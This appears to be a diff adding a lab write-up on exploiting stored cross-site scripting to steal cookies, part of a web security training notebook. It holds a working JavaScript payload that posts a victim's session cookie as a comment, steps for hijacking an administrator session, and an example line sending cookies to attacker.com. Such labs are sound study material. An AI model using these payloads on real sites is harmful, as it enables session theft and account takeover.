@@ -500,3 +500,42 @@ Explanation:
 Real-World Impact:
 
 · Modern web applications heavily use template literals. Attackers can exploit this by injecting expressions like ${fetch('https://attacker.com/?c='+document.cookie)} to steal user sessions without using traditional HTML tags.
+
+## 🧪 Lab 21: Exploiting cross-site scripting to steal cookies
+
+**Concept:** 
+Stored XSS vulnerability in the blog comment section. A simulated victim views all comments. Since Burp Collaborator is unavailable in Community Edition and external interactions are blocked, we use a CSRF-like fetch request from the victim's browser to post their `document.cookie` as a new comment on the site itself.
+
+**Methodology:**
+1. Identified Stored XSS in the comment field (no sanitization).
+2. Crafted a JavaScript payload that grabs the CSRF token, submits a form via `fetch('/post/comment')` with `document.cookie` as the comment body.
+3. Posted the payload (using `postId=4`).
+4. Waited for the victim bot to view the comment and execute the script.
+5. Refreshed the page and retrieved the victim's session cookie from the `victim_cookie` comment.
+6. Replaced our own `session` cookie in Burp Repeater/DevTools with the victim's cookie and accessed `/my-account`.
+7. Logged in as `administrator` (Session Hijacking).
+
+**Payload Used:**
+```html
+<script>
+window.addEventListener('DOMContentLoaded', function() {
+    var token = document.getElementsByName('csrf')[0].value;
+    var data = new FormData();
+    data.append('csrf', token);
+    data.append('postId', 4);
+    data.append('comment', document.cookie);
+    data.append('name', 'victim_cookie');
+    data.append('email', 'victim@test.com');
+    data.append('website', 'http://test.com');
+    fetch('/post/comment', {
+        method: 'POST',
+        mode: 'no-cors',
+        body: data
+    });
+});
+</script>
+
+Real-World Impact:
+
+· Session Hijacking: Stealing a session cookie allows an attacker to impersonate the victim without knowing their credentials, leading to complete Account Takeover (ATO).
+· Mitigation: Always set HttpOnly on session cookies to block JavaScript access, and enforce SameSite attributes.
